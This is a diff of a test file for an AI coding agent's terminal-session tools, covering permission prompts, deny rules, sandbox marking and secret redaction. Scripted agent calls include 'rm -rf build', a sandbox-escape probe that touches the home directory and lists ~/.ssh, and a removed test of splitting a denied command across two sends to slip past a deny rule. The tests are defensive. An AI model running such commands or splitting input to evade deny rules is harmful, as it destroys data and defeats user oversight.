+    const pv = await reg.get("session_send")!.preview!({ name: "dev", text: "ech", enter: false }, ctx)
+    expect(pv).toMatchObject({ kind: "command", command: "ech\n[without Enter]", cwd: 'terminal session "dev"' })
+    const shown = (pv as { screen?: string }).screen ?? ""
+    expect(shown).toContain("[REDACTED:github]")
+    expect(shown).not.toContain(fake)
+    expect(shown.split("\n").length).toBeLessThanOrEqual(8)
+    // M1: la decisión suponía otra cosa (en la jaula, otro pid, otra hora): no se escribe nada
+    const v = m.view("dev")!
     for (const [assumed, why] of [
-      [{ ...before, jailed: true }, "it now runs outside the sandbox"],
-      [{ ...before, pending: "" }, "what is typed in it changed"],
-      [{ ...before, pid: 1 }, "it was started again"],
+      [{ ...v, jailed: true }, "it now runs outside the sandbox"],
+      [{ ...v, pid: 1 }, "it was started again"],
+      [{ ...v, started: v.started + 1 }, "it was started again"],
     ] as const) {
-      const r = await reg.run("session_send", { name: "dev", text: "o nope" }, ctx, { session: assumed })
+      const r = await reg.run("session_send", { name: "dev", text: "echo nope" }, ctx, { session: assumed })
       expect(r).toEqual({ ok: false, output: `Error: the terminal session "dev" changed since this was decided (${why}); nothing was sent: send it again to be asked` })
     }
-    expect(m.view("dev")!.pending).toBe("ech")
     expect(await m.capture("dev", 5)).not.toContain("nope")
-    // la línea completa corre: `ech` + `o typed-$((2+3))`
-    await reg.run("session_send", { name: "dev", text: "o typed-$((2+3))" }, ctx, { session: m.view("dev")! })
+    await reg.run("session_send", { name: "dev", text: "echo typed-$((2+3))" }, ctx, { session: v })
     for (let i = 0; i < 30 && !(await m.capture("dev", 20)).includes("typed-5"); i++) await Bun.sleep(50)
     expect(await m.capture("dev", 20)).toContain("typed-5")
-    expect(m.view("dev")!.pending).toBe("")
-    // un cd: la carpeta deja de saberse, también para otra corrida de chimp (@chimp_cwd vacía)
-    await reg.run("session_send", { name: "dev", text: "cd /" }, ctx, { session: m.view("dev")! })
-    expect(m.view("dev")!.cwd).toBeNull()
+    // otra corrida de chimp ve la misma identidad, pero no que la creó el modelo de esta corrida
     const later = new TerminalSessions({ settings, bin: TMUX!, stateDir, env, project: () => project, jail: () => null })
     await later.list()
-    expect(later.view("dev")).toMatchObject({ cwd: null, pending: null, agent: false })
+    expect(later.view("dev")).toEqual({ ...v, agent: false })
     // detener: la decisión suponía otro pid → no se detiene
-    const stop = await reg.run("session_stop", { name: "dev" }, ctx, { session: { ...m.view("dev")!, pid: 1 } })
+    const stop = await reg.run("session_stop", { name: "dev" }, ctx, { session: { ...v, pid: 1 } })
     expect(stop.output).toContain("nothing was stopped: stop it again to be asked")
-    expect((await m.list()).map((w) => [w.name, w.alive])).toEqual([["dev", true]])
+    expect((await m.list()).map((x) => [x.name, x.alive])).toEqual([["dev", true]])
     expect((await reg.run("session_stop", { name: "dev" }, ctx, { session: m.view("dev")! })).ok).toBe(true)
   })
 })
@@ -590,7 +546,7 @@ describe.skipIf(!OK)("through the controller, with tmux for real", () => {
     }
   })
 
-  test("deny and ask: a bash: deny rule stops session_start and session_send text; keys only do not ask; a name in use errors", async () => {
+  test('deny and ask: a bash: deny rule stops session_start and session_send text; "allow sends to dev for this run" covers later text and keys to that window; a name in use errors', async () => {
     const { stateDir } = stateRoot()
     const dir = realpathSync(tempDir())
     writeFileSync(join(dir, "README.md"), "# demo\n")
@@ -605,13 +561,15 @@ describe.skipIf(!OK)("through the controller, with tmux for real", () => {
         reply({ calls: [{ name: "session_send", arguments: { name: "dev", text: "rm -rf build" } }] }),
         reply({ calls: [{ name: "session_send", arguments: { name: "dev", text: "hello-there" } }] }),
         reply({ calls: [{ name: "session_start", arguments: { name: "dev", command: "exec cat" } }] }),
+        reply({ calls: [{ name: "session_send", arguments: { name: "dev", text: "again" } }] }),
         reply({ calls: [{ name: "session_send", arguments: { name: "dev", keys: ["C-d"] } }] }),
         reply({ calls: [{ name: "session_read", arguments: {} }] }),
         reply({ text: "Done." }),
       ],
     })
     sockets.add(u.controller.terminal!.socket)
-    const a = autoAnswer(u)
+    // el texto a dev: "allow sends to dev for this run"
+    const a = autoAnswer(u, (p) => (p.tool === "session_send" ? "session" : "once"))
     try {
       await u.ready()
       u.controller.submit("go")
@@ -622,15 +580,17 @@ describe.skipIf(!OK)("through the controller, with tmux for real", () => {
       expect(outs[2]).toContain('denied by rule "bash:rm" in config.json')
       expect(outs[3]).toContain("hello-there")
       expect(outs[4]).toContain('a terminal session named "dev" is already running; pick another name or stop it first')
-      expect(outs[5]).toContain('Sent to "dev".')
+      expect(outs[5]).toContain("again")
+      expect(outs[6]).toContain('Sent to "dev".')
       // cat terminó con C-d: la ventana se queda con su código
-      expect(outs[6]).toMatch(/dev\s+exit(ed| 0)\s/)
-      // preguntó solo el arranque, el texto y el segundo arranque (las teclas no; los negados tampoco)
-      expect(a.asked.map((p) => [p.tool, p.rule])).toEqual([
-        ["session_start", "bash=exec cat"],
-        ["session_send", "bash:hello-there"],
-        ["session_start", "bash=exec cat"],
-      ])
+      expect(outs[7]).toMatch(/dev\s+exit(ed| 0)\s/)
+      // preguntó el arranque, el primer texto (con la pantalla real y la confianza en esa ventana) y el segundo arranque;
+      // después de "allow sends to dev", ni el texto ni C-d (sin jaula, las de señal también preguntarían); los negados no
+      expect(a.asked.map((p) => p.tool)).toEqual(["session_start", "session_send", "session_start"])
+      const trust = a.asked[1]!.rule
+      expect(trust).toMatch(/^session_send:dev@\d+-\d+$/)
+      expect([...u.controller.policy.sessionRules]).toEqual([trust])
+      expect(a.asked[1]!.preview).toMatchObject({ kind: "command", command: "hello-there", cwd: 'terminal session "dev"' })
     } finally {
       a.off()
       await u.close()
@@ -785,7 +745,7 @@ describe.skipIf(!OK)("through the controller, with tmux for real", () => {
     }
   })
 
-  test.skipIf(!BWRAP)("with the real sandbox: a window runs jailed (marked), sandbox: false asks once and is marked outside; text for it asks once too", async () => {
+  test.skipIf(!BWRAP)("with the real sandbox: a window runs jailed (marked), sandbox: false asks once and is marked outside; text and even C-c for it ask once too", async () => {
     const { root, state, stateDir } = stateRoot()
     const home = join(root, "home")
     mkdirSync(join(home, ".ssh"), { recursive: true })
@@ -803,6 +763,7 @@ describe.skipIf(!OK)("through the controller, with tmux for real", () => {
         reply({ calls: [{ name: "session_start", arguments: { name: "out", command: "echo out-done; exec cat", sandbox: false } }] }),
         reply({ calls: [{ name: "session_send", arguments: { name: "out", text: "outside-text" } }] }),
         reply({ calls: [{ name: "session_send", arguments: { name: "out", keys: ["C-c"] } }] }),
+        reply({ calls: [{ name: "session_send", arguments: { name: "in", keys: ["C-c"] } }] }),
         reply({ text: "Done." }),
       ],
     })
@@ -820,14 +781,17 @@ describe.skipIf(!OK)("through the controller, with tmux for real", () => {
       expect(existsSync(join(home, "escaped"))).toBe(false)
       expect(outs[2]).toContain('Terminal session "out" started outside the sandbox')
       expect(f).toContain("⚠ outside the sandbox")
-      expect(a.asked.map((p) => [p.tool, p.rule, p.once === true])).toEqual([
+      // a la de dentro: el texto pregunta (con la confianza en esa ventana); a la de fuera, todo una vez, también C-c
+      expect(a.asked.map((p) => [p.tool, p.rule.replace(/@\d+-\d+$/, "@…"), p.once === true])).toEqual([
         ["session_start", "bash=touch " + shQuote(join(home, "escaped")) + " 2>&1; ls " + shQuote(join(home, ".ssh")) + " 2>&1; echo in-done; exec cat", false],
-        ["session_send", "bash:inside-text", false],
+        ["session_send", "session_send:in@…", false],
         ["session_start", "bash=echo out-done; exec cat", true],
-        ["session_send", "bash=outside-text", true],
+        ["session_send", "out", true],
+        ["session_send", "out", true],
       ])
       expect(a.asked[2]!.note).toContain(OUTSIDE_SANDBOX_NOTE)
       expect(a.asked[3]!.note!.startsWith(OUTSIDE_SESSION_NOTE)).toBe(true)
+      expect(a.asked[4]!.note!.startsWith(OUTSIDE_SESSION_NOTE)).toBe(true)
       const ws = await u.controller.terminal!.list()
       expect(ws.map((w) => [w.name, w.jailed])).toEqual([
         ["in", true],
@@ -843,7 +807,7 @@ describe.skipIf(!OK)("through the controller, with tmux for real", () => {
     }
   })
 
-  test("C1 through the controller: `r` + `m -rf build` is denied, editing keys ask once, the model's own session stops without asking, one made with /sessions new asks; M2: /sessions is redacted", async () => {
+  test("through the controller: deny bash:rm denies `rm -rf build`; an open quote and the keys that finish it each ask, and the dialog shows the pane's real lines; C-c to a window without the sandbox asks; the model's own session stops without asking, one made with /sessions new asks; M2: /sessions is redacted", async () => {
     const { stateDir } = stateRoot()
     const dir = realpathSync(tempDir())
     mkdirSync(join(dir, "build"))
@@ -856,8 +820,8 @@ describe.skipIf(!OK)("through the controller, with tmux for real", () => {
       height: 50,
       responses: [
         reply({ calls: [{ name: "session_start", arguments: { name: "dev", command: "exec bash --norc --noprofile" } }] }),
-        reply({ calls: [{ name: "session_send", arguments: { name: "dev", text: "r", enter: false } }] }),
-        reply({ calls: [{ name: "session_send", arguments: { name: "dev", text: "m -rf build" } }] }),
+        reply({ calls: [{ name: "session_send", arguments: { name: "dev", text: "rm -rf build" } }] }),
+        reply({ calls: [{ name: "session_send", arguments: { name: "dev", text: 'echo "half' } }] }),
         reply({ calls: [{ name: "session_send", arguments: { name: "dev", keys: ["BSpace", "Enter"] } }] }),
         reply({ calls: [{ name: "session_send", arguments: { name: "dev", keys: ["C-c"] } }] }),
         reply({ calls: [{ name: "session_stop", arguments: { name: "dev" } }] }),
@@ -866,8 +830,8 @@ describe.skipIf(!OK)("through the controller, with tmux for real", () => {
       ],
     })
     sockets.add(u.controller.terminal!.socket)
-    // el diálogo de las teclas: no; el de detener la del usuario: una vez
-    const a = autoAnswer(u, (p) => (p.tool === "session_send" ? "deny" : "once"))
+    // el diálogo de las teclas que terminarían la línea: no; lo demás: una vez
+    const a = autoAnswer(u, (p) => (String((p.preview as { command?: string }).command ?? "").includes("BSpace") ? "deny" : "once"))
     try {
       await u.ready()
       // la del usuario (la regla "bash" la permite: sin diálogo); su comando lleva una llave
@@ -885,20 +849,21 @@ describe.skipIf(!OK)("through the controller, with tmux for real", () => {
       await answered(u)
       const outs = toolOutputs(u)
       expect(outs[0]).toContain('Terminal session "dev" started')
-      expect(outs[1]).toContain('Sent to "dev".')
-      expect(outs[2]).toContain('denied by rule "bash:rm" in config.json')
+      expect(outs[1]).toContain('denied by rule "bash:rm" in config.json')
+      expect(outs[2]).toContain('Sent to "dev".')
       expect(outs[3]).toContain("the user denied this tool call")
       expect(outs[4]).toContain('Sent to "dev".')
       expect(outs[5]).toBe('Terminal session "dev" stopped.')
       expect(outs[6]).toBe('Terminal session "db" stopped.')
-      // el arranque pregunta (un bash interactivo podría correr lo que una regla deny bloquea); escribir `r` no
-      expect(a.asked.map((p) => [p.tool, p.once === true])).toEqual([
-        ["session_start", false],
-        ["session_send", true],
-        ["session_stop", false],
-      ])
-      expect(a.asked[1]!.note).toContain("edits or re-runs a line chimp can not see: BSpace")
-      expect(a.asked[2]!.note).toContain(NOT_MODEL_SESSION_NOTE)
+      // el arranque pregunta (un bash interactivo podría correr lo que una regla deny bloquea); la regla allow "bash" no
+      // aprueba ningún envío; sin jaula, C-c también pregunta
+      expect(a.asked.map((p) => p.tool)).toEqual(["session_start", "session_send", "session_send", "session_send", "session_stop"])
+      // las teclas que cerrarían la comilla: el diálogo muestra la línea a medio terminar y la continuación de bash
+      expect(a.asked[2]!.preview).toMatchObject({ kind: "command", command: "[keys: BSpace Enter]" })
+      const screen = (a.asked[2]!.preview as { screen?: string }).screen ?? ""
+      expect(screen).toContain('echo "half')
+      expect(screen.split("\n").at(-1)).toBe(">")
+      expect(a.asked[4]!.note).toContain(NOT_MODEL_SESSION_NOTE)
       expect(readFileSync(join(dir, "build", "keep.txt"), "utf8")).toBe("keep\n")
     } finally {
       a.off()
